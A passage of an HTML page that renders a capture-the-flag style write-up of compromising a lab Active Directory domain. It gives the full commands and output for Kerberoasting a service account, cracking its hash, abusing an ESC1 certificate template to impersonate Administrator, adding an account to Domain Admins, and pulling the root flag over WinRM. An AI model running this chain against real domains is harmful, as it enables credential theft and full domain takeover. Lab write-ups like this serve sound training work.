+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  32
+    Template Name                       : UserSignature
+    Display Name                        : User Signature Only
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Secure Email
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Users
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Users
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+  33
+    Template Name                       : User
+    Display Name                        : User
+    Certificate Authorities             : hacksmarter-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Encrypting File System
+                                          Secure Email
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-09-21T15:42:14+00:00
+    Template Last Modified              : 2025-09-21T15:42:14+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Users
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+      Object Control Permissions
+        Owner                           : HACKSMARTER.LOCAL\Enterprise Admins
+        Full Control Principals         : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Owner Principals          : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Dacl Principals           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+        Write Property Enroll           : HACKSMARTER.LOCAL\Domain Admins
+                                          HACKSMARTER.LOCAL\Domain Users
+                                          HACKSMARTER.LOCAL\Enterprise Admins
+    [+] User Enrollable Principals      : HACKSMARTER.LOCAL\Domain Users
+    [*] Remarks
+      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+##### Exploiting ESC1 on `AI_Takeover`
+>[!NOTE] Need password of `Soulkiller.svc`
+
+- Kerberoasting
+```bash
+[manthan@manthanbhatt Arasaka]$ bloodyad -d hacksmarter.local -u 'Yorinobu' -p 'Password123!' --host $target set object 'Soulkiller.svc' servicePrincipalName -v 'fake/SPN'
+[+] Soulkiller.svc's servicePrincipalName has been updated
+[manthan@manthanbhatt Arasaka]$ 
+```
+```bash
+[manthan@manthanbhatt Arasaka]$ nxc ldap $target -u 'Yorinobu' -p 'Password123!' -d hacksmarter.local --kerberoasting soulkillerHash.txt
+LDAP        10.1.30.201     389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:hacksmarter.local) (signing:None) (channel binding:Never) 
+LDAP        10.1.30.201     389    DC01             [+] hacksmarter.local\Yorinobu:Password123! 
+LDAP        10.1.30.201     389    DC01             [*] Skipping disabled account: krbtgt
+LDAP        10.1.30.201     389    DC01             [*] Total of records returned 2
+LDAP        10.1.30.201     389    DC01             [*] sAMAccountName: alt.svc, memberOf: [], pwdLastSet: 2025-09-21 20:37:42.894050, lastLogon: 2026-12-02 15:11:02.358921
+LDAP        10.1.30.201     389    DC01             [REDACTED]
+LDAP        10.1.30.201     389    DC01             [*] sAMAccountName: Soulkiller.svc, memberOf: [], pwdLastSet: 2025-09-21 21:00:13.900225, lastLogon: <never>
+LDAP        10.1.30.201     389    DC01             [REDACTED]
+[manthan@manthanbhatt Arasaka]$ 
+```
+
+##### Soulkiller.svc Hash
+```bash
+[REDACTED]
+```
+##### Cracking `Soulkiller.svc` hash
+```bash
+[manthan@manthanbhatt Arasaka]$ hashcat -m 13100 soulkillerHash.txt /usr/share/wordlists/rockyou.txt 
+[REDACTED]
+```
+
+##### Soulkiller.svc Creds
+```bash
+Soulkiller.svc:[REDACTED]
+```
+
+- Requesting the cert
+```bash
+certipy req -u 'Soulkiller.svc@hacksmarter.local' -p '[REDACTED]' -dc-ip $target -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' -upn 'Administrator@hacksmarter.local'
+```
+
+```bash
+[manthan@manthanbhatt Arasaka]$ certipy req -u 'Soulkiller.svc@hacksmarter.local' -p '[REDACTED]' -dc-ip $target -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' -upn 'Administrator@hacksmarter.local'
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Request ID is 4
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'Administrator@hacksmarter.local'
+[*] Certificate has no object SID
+[*] Try using -sid to set the object SID or see the wiki for more details
+[*] Saving certificate and private key to 'administrator.pfx'
+[*] Wrote certificate and private key to 'administrator.pfx'
+[manthan@manthanbhatt Arasaka]$ 
+```
+```bash
+[manthan@manthanbhatt Arasaka]$ certipy auth -pfx administrator.pfx -dc-ip $target -debug
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[+] Target name (-target) and DC host (-dc-host) not specified. Using domain '' as target name. This might fail for cross-realm operations
+[+] Nameserver: '10.1.30.201'
+[+] DC IP: '10.1.30.201'
+[+] DC Host: ''
+[+] Target IP: '10.1.30.201'
+[+] Remote Name: '10.1.30.201'
+[+] Domain: ''
+[+] Username: ''
+[*] Certificate identities:
+[*]     SAN UPN: 'Administrator@hacksmarter.local'
+[*] Using principal: 'administrator@hacksmarter.local'
+[*] Trying to get TGT...
+[+] Sending AS-REQ to KDC hacksmarter.local (10.1.30.201)
+[-] Got error while trying to request TGT: Kerberos SessionError: KDC_ERR_KEY_EXPIRED(Password has expired; change password to reset)
+Traceback (most recent call last):
+  File "/usr/share/certipy/venv/lib/python3.14/site-packages/certipy/commands/auth.py", line 596, in kerberos_authentication
+    tgt = sendReceive(as_req, domain, self.target.target_ip)
+  File "/usr/share/certipy/venv/lib/python3.14/site-packages/impacket/krb5/kerberosv5.py", line 93, in sendReceive
+    raise krbError
+impacket.krb5.kerberosv5.KerberosError: Kerberos SessionError: KDC_ERR_KEY_EXPIRED(Password has expired; change password to reset)
+[-] See the wiki for more information
+```
+- Password for administrator is expired in the AD
+
+- Adding `alt.svc` to `Domain Admin` Group
+```bash
+[manthan@manthanbhatt Arasaka]$ certipy auth -pfx administrator.pfx -dc-ip $target -debug -ldap-shell
+
+
+
+# add_user_to_group alt.svc "Domain Admins"
+Adding user: alt.svc to group Domain Admins result: OK
+```
+
+##### Accessing Administrator through alt.svc
+```bash
+[manthan@manthanbhatt Arasaka]$ evil-winrm -i $target -u 'alt.svc' -p '[REDACTED]'
+*Evil-WinRM* PS C:\Users\alt.svc\Documents> dir "C:/Users/Administrator/Desktop/"
+
+
+    Directory: C:\Users\Administrator\Desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         6/21/2016   3:36 PM            527 EC2 Feedback.website
+-a----         6/21/2016   3:36 PM            554 EC2 Microsoft Windows Guide.website
+-a----         9/21/2025   3:31 PM             32 root.txt
+*Evil-WinRM* PS C:\Users\alt.svc\Documents> download "C:/Users/Administrator/Desktop/root.txt"
+                                        
+Info: Downloading C:/Users/Administrator/Desktop/root.txt to root.txt
+                                        
+Info: Download successful!
+```
+![](img/04-administrator-root-flag-redacted.png)
+</script>
+<script src="https://cdn.jsdelivr.net/npm/marked@12.0.2/marked.min.js"></script>
+<script>document.getElementById("out").innerHTML=marked.parse(document.getElementById("md").textContent);</script>
+</body></html>
